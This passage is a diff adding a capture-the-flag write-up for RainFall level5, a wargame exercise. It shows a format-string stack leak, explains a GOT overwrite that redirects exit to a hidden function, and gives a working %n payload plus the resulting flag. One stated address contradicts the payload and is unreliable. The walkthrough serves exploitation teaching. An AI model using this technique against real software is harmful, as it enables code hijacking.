@@ -68,3 +68,29 @@ void main(void)
 }
 ```
 
+Similar to last level, we have format string vulnerability here and we can find out that our buffer is at the 4th address on the stack.
+
+```shell
+level5@RainFall:~$ ./level5
+AAAA%p.%p.%p.%p.%p.%p.%p.%p.%p.%p
+AAAA0x200.0xb7fd1ac0.0xb7ff37d0.0x41414141.0x252e7025.0x70252e70.0x2e70252e.0x252e7025.0x70252e70.0x2e70252e
+```
+
+In the source code, we can see that function `n` is being called and exit right after, so we need to somehow call the function `o`, which is not used anywhere.
+
+![image](https://github.com/hennneh/rainfall/assets/50553280/c929764d-81fa-4065-b8fc-4788dc2bf360)
+
+We know that `exit` function is a libc function. This means that the code for `exit` is not in the binary and it has to link with libc somehow. This linking process starts in the `.got.plt` segment of the binary. We can replace the address that `exit` supposed to link to with function `o` address.
+
+The function `o` address is at `0x080484a4` and `exit` on `.got.plt` at `0x080484a4`. With these we can build our payload
+
+```python
+python -c 'print "\x38\x98\x04\x08" + "%134513824d" + "%4$n"'
+```
+
+Let's run it
+```
+level5@RainFall:~$ cat /tmp/payload - | ./level5
+[...]
+d3b7bf1025225bd715fa8ccb54ef06ca70b9125ac855aeab4878217177f41a31
+```
